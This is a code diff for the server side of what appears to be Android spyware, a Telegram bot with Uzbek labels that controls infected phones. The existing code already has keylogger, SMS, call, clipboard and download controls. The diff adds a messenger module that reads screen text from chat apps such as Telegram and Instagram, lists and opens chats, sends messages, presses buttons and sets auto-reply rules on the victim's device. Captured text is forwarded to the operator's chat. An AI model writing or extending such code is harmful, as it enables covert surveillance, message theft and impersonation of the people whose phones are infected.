@@ -208,6 +208,14 @@ app.post('/api/report', async (req, res) => {
       return res.json({ ok: true });
     }
 
+    // msg_* -> Messenger buyruqlari uchun maxsus format
+    if (command && command.startsWith('msg_')) {
+      const preview = text.length > 4000 ? text.slice(0, 4000) + '\n...[qisqartirildi]' : text;
+      const label = command.replace('msg_', '💬 ').toUpperCase();
+      await bot.sendMessage(chatId, `${label}\n📱 ${dev.deviceId} (${dev.model})\n──────────\n${preview}`);
+      return res.json({ ok: true });
+    }
+
     await sendToTelegram(chatId, dev, text, mime);
     res.json({ ok: true });
   } catch (e) { res.status(500).json({ ok: false, error: e.message }); }
@@ -277,6 +285,7 @@ function deviceHomeMenu(deviceId) {
       [B("🖼 Media", `dmenu:${deviceId}:med`), B("📍 Aloqa", `dmenu:${deviceId}:com`)],
       [B("⚙️ Boshqaruv", `dmenu:${deviceId}:ctl`), B("🔐 Xavfsizlik", `dmenu:${deviceId}:sec`)],
       [B("🔑 Keylogger", `dmenu:${deviceId}:key`), B("🩺 Diagnostika", `dmenu:${deviceId}:sys`)],
+      [B("💬 Messenjerlar", `dmenu:${deviceId}:msg`)],
       [B("⬅️ Qurilmalar", 'menu:devices')]
     ]
   };
@@ -362,6 +371,18 @@ function sectionKeyboard(section, deviceId) {
         [B("🩺 Diagnostika", r('diag'))],
         [back]
       ];
+    case 'msg':
+      return [
+        [B("📖 Ekran matni", r('msg_screen')), B("🔘 Tugmalar", r('msg_buttons'))],
+        [B("💬 Chatlar ro'yxati", r('msg_list')), B("🔍 Chat ochish", `ask:${deviceId}:msgopen`)],
+        [B("✉️ Xabar yuborish", `ask:${deviceId}:msgsend`)],
+        [B("👆 Tugma bosish", `ask:${deviceId}:msgclick`)],
+        [B("✅ Avto javob ON", r('msg_auto_on')), B("❌ Avto javob OFF", r('msg_auto_off'))],
+        [B("➕ Qoida qo'shish", `ask:${deviceId}:msgrule`)],
+        [B("📄 Qoidalar (JSON)", r('msg_auto_json')), B("🗑 Qoidalarni tozalash", r('msg_auto_clear'))],
+        [B("📝 Default javob", `ask:${deviceId}:msgdef`)],
+        [back]
+      ];
     default:
       return deviceHomeMenu(deviceId).inline_keyboard;
   }
@@ -372,7 +393,12 @@ const PROMPTS = {
   call: { text: '📞 Telefon raqamni yuboring:', cmd: 'call' },
   sms: { text: "📤 SMS: raqam|matn ko'rinishida yuboring:", cmd: 'sendsms' },
   clip: { text: "📋 Clipboardga yoziladigan matnni yuboring:", cmd: 'clipboard_set' },
-  dl: { text: '⬇️ Fayl URL manzilini yuboring:', cmd: 'download' }
+  dl: { text: '⬇️ Fayl URL manzilini yuboring:', cmd: 'download' },
+  msgopen: { text: '🔍 Chat nomini yuboring (masalan: Telegram yoki Instagram):', cmd: 'msg_open' },
+  msgsend: { text: '✉️ Yuboriladigan xabar matnini kiriting:', cmd: 'msg_send' },
+  msgclick: { text: '👆 Bosiladigan tugma matnini kiriting:', cmd: 'msg_click' },
+  msgrule: { text: "➕ Qoida: kalit|javob ko'rinishida yuboring:", cmd: 'msg_auto_set' },
+  msgdef: { text: '📝 Default avto javob matnini kiriting:', cmd: 'msg_auto_default' }
 };
 
 // ================== BOT ==================
